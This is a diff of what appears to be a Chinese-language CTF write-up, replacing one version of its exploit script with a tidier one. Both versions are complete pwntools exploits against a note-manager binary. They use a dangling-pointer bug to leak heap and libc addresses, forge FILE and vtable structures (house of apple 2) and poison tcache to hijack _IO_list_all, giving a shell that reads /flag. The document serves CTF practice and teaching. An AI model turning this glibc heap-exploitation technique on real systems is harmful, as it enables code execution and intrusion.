@@ -260,138 +260,132 @@ add(25, 0x20, p64(fake_file) + p64(0) * 3)  # 落到 _IO_list_all
 ## exp
 
 ```python
+#!/usr/bin/env python3
 import sys
 import time
 
 from pwn import *
 
 context.arch = 'amd64'
-context.log_level = 'info'
-
-BIN = './ghost'
 libc = ELF('./libc.so.6', checksec=False)
-
-MAIN_ARENA_BINS = 0x21ACE0
-IO_LIST_ALL = libc.symbols['_IO_list_all']
-IO_WFILE_JUMPS = libc.symbols['_IO_wfile_jumps']
-SYSTEM = libc.symbols['system']
-
-io = process(BIN)
+p = remote(sys.argv[1], int(sys.argv[2])) if args.REMOTE else process('./ghost')
 
 
-def sync(io):
-    io.recvuntil(b"> ")
+def menu():
+    p.recvuntil(b'> ')
 
 
-def add(io, i, sz, data, title=b"note"):
-    io.sendline(b"1")
+def add(i, size, data, title=b'n'):
+    p.sendline(b'1')
     time.sleep(0.05)
-    io.sendline(str(i).encode())
-    io.recvuntil("标题: ".encode())
-    io.sendline(title)
-    io.recvuntil("大小: ".encode())
-    io.sendline(str(sz).encode())
-    io.recvuntil("内容: ".encode())
-    io.send(data)
-    sync(io)
+    p.sendline(str(i).encode())
+    p.recvuntil('标题: '.encode())
+    p.sendline(title)
+    p.recvuntil('大小: '.encode())
+    p.sendline(str(size).encode())
+    p.recvuntil('内容: '.encode())
+    p.send(data)
+    menu()
 
 
-def dele(io, i):
-    io.sendline(b"2")
+def dele(i):
+    p.sendline(b'2')
     time.sleep(0.05)
-    io.sendline(str(i).encode())
-    sync(io)
+    p.sendline(str(i).encode())
+    menu()
 
 
-def show(io, i, n):
-    io.sendline(b"3")
+def show(i, n):
+    p.sendline(b'3')
     time.sleep(0.05)
-    io.sendline(str(i).encode())
-    io.recvuntil("长度: ".encode())
-    io.recvline()
-    data = io.recvn(n)
-    io.recvline()
-    sync(io)
+    p.sendline(str(i).encode())
+    p.recvuntil('长度: '.encode())
+    p.recvline()
+    data = p.recvn(n)
+    p.recvline()
+    menu()
     return data
 
 
-def edit(io, i, data):
-    io.sendline(b"4")
+def edit(i, data):
+    p.sendline(b'4')
     time.sleep(0.05)
-    io.sendline(str(i).encode())
+    p.sendline(str(i).encode())
     time.sleep(0.05)
-    io.send(data)
-    sync(io)
+    p.send(data)
+    menu()
 
 
-def dup(io, src, dst):
-    io.sendline(b"6")
+def dup(a, b):
+    p.sendline(b'6')
     time.sleep(0.05)
-    io.sendline(str(src).encode())
-    io.recvuntil("目标槽位: ".encode())
-    io.sendline(str(dst).encode())
-    sync(io)
+    p.sendline(str(a).encode())
+    p.recvuntil('目标槽位: '.encode())
+    p.sendline(str(b).encode())
+    menu()
 
 
-io.recvuntil("LADD".encode())
-sync(io)
+p.recvuntil(b'LADD')
+menu()
 
-add(io, 0, 0x20, b"A" * 0x20, b"a")
-add(io, 1, 0x20, b"B" * 0x20, b"b")
+# 复制一份、删掉副本，原槽位留下野指针
+add(0, 0x20, b'A' * 0x20, b'a')
+add(1, 0x20, b'B' * 0x20, b'b')
+dup(0, 2)
+dele(2)
+dup(1, 3)
+dele(3)
 
-dup(io, 0, 2)
-dele(io, 2)
-dup(io, 1, 3)
-dele(io, 3)
-
-mangled = u64(show(io, 0, 0x20)[:8])
-u0 = u64(show(io, 1, 0x20)[:8]) ^ mangled
+mangled = u64(show(0, 0x20)[:8])
+u0 = u64(show(1, 0x20)[:8]) ^ mangled
 u1 = u0 + 0x30
 
-fake_file = u0 + 0x60
-fake_wide = u0 + 0x150
-fake_vt = u0 + 0x250
-add(io, 4, 0xE0, b"F" * 0xE0)
-add(io, 5, 0xF8, b"W" * 0xF8)
-add(io, 6, 0x80, b"V" * 0x80)
+# 伪造结构用的三块堆，地址先占好
+fake_file, fake_wide, fake_vt = u0 + 0x60, u0 + 0x150, u0 + 0x250
+add(4, 0xE0, b'F' * 0xE0)
+add(5, 0xF8, b'W' * 0xF8)
+add(6, 0x80, b'V' * 0x80)
 
+# 8 个 0x110，前 7 个塞满 tcache，第 8 个进 unsorted bin
 for i in range(7, 15):
-    add(io, i, 0x100, b"C" * 0x100)
-add(io, 15, 0x100, b"guard")
+    add(i, 0x100, b'C' * 0x100)
+add(15, 0x100, b'guard')
 for i in range(7, 14):
-    dup(io, i, 20)
-    dele(io, 20)
-dup(io, 14, 20)
-dele(io, 20)
+    dup(i, 20)
+    dele(20)
+dup(14, 20)
+dele(20)
+libc.address = u64(show(14, 0x100)[:8]) - 0x21ACE0
 
-libc_base = u64(show(io, 14, 0x100)[:8]) - MAIN_ARENA_BINS
+# house of apple 2：假 FILE + 假 wide_data + 假 vtable
+f = bytearray(0xE0)
+f[0x00:0x08] = b'  sh;\x00\x00\x00'
+f[0x28:0x30] = p64(1)
+f[0xA0:0xA8] = p64(fake_wide)
+f[0xD8:0xE0] = p64(libc.sym['_IO_wfile_jumps'])
 
-file_payload = bytearray(0xE0)
-file_payload[0x00:0x08] = b"  sh;\x00\x00\x00"
-file_payload[0x28:0x30] = p64(1)                    # _IO_write_ptr
-file_payload[0xA0:0xA8] = p64(fake_wide)            # _wide_data
-file_payload[0xD8:0xE0] = p64(libc_base + IO_WFILE_JUMPS)
+w = bytearray(0xF8)
+w[0x20:0x28] = p64(1)
+w[0xE0:0xE8] = p64(fake_vt)
 
-wide_payload = bytearray(0xF8)
-wide_payload[0x20:0x28] = p64(1)                    # _IO_write_ptr
-wide_payload[0xE0:0xE8] = p64(fake_vt)              # _wide_vtable
+v = bytearray(0x80)
+v[0x68:0x70] = p64(libc.sym['system'])
 
-vt_payload = bytearray(0x80)
-vt_payload[0x68:0x70] = p64(libc_base + SYSTEM)
+edit(4, bytes(f))
+edit(5, bytes(w))
+edit(6, bytes(v))
 
-edit(io, 4, bytes(file_payload))
-edit(io, 5, bytes(wide_payload))
-edit(io, 6, bytes(vt_payload))
+# tcache poisoning，把 _IO_list_all 换成假 FILE
+edit(1, p64(libc.sym['_IO_list_all'] ^ (u1 >> 12)))
+add(24, 0x20, b'X' * 0x20)
+add(25, 0x20, p64(fake_file) + p64(0) * 3)
 
-edit(io, 1, p64(libc_base + IO_LIST_ALL ^ (u1 >> 12)))
-add(io, 24, 0x20, b"X" * 0x20)
-add(io, 25, 0x20, p64(fake_file) + p64(0) * 3)
-
-io.sendline(b"12")
+p.sendline(b'12')
 time.sleep(0.3)
-io.sendline(b"cat /flag")
+p.sendline(b'cat /flag')
 time.sleep(0.5)
-print(io.recvrepeat(2).decode(errors="replace"), end="")
+print(p.recvrepeat(2).decode(errors='replace'), end='')
+
 ```
 
 ## 跑一下
